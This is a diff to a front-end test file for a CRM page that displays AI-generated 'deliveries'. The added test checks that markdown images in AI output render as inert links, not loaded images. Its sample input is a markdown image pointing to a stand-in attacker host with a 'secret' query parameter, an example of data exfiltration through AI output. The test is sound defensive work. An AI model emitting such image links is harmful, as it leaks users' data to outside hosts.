@@ -147,6 +147,23 @@ describe('AI deliveries page', () => {
     expect(mocks.copy).toHaveBeenCalledWith(content);
   });
 
+  it('never loads an image of a delivery: it is a link to tap', async () => {
+    const content = 'Arte: ![banner](https://evil.example/x.png?d=segredo)';
+    CrmAiDeliveriesAPI.get.mockResolvedValue(
+      answer([delivery(1, { content })])
+    );
+    const wrapper = await mountPage();
+
+    await find(wrapper, 'delivery-toggle').trigger('click');
+    const shown = find(wrapper, 'delivery-content');
+    expect(shown.find('img').exists()).toBe(false);
+    expect(shown.find('a').attributes()).toMatchObject({
+      href: 'https://evil.example/x.png?d=segredo',
+      rel: 'noreferrer noopener nofollow',
+    });
+    expect(shown.find('a').text()).toBe('banner');
+  });
+
   it('offers to switch the general agent on, only to administrators', async () => {
     CrmAiDeliveriesAPI.get.mockResolvedValue(
       answer([], { general_agent_on: false, budget_cents: null })
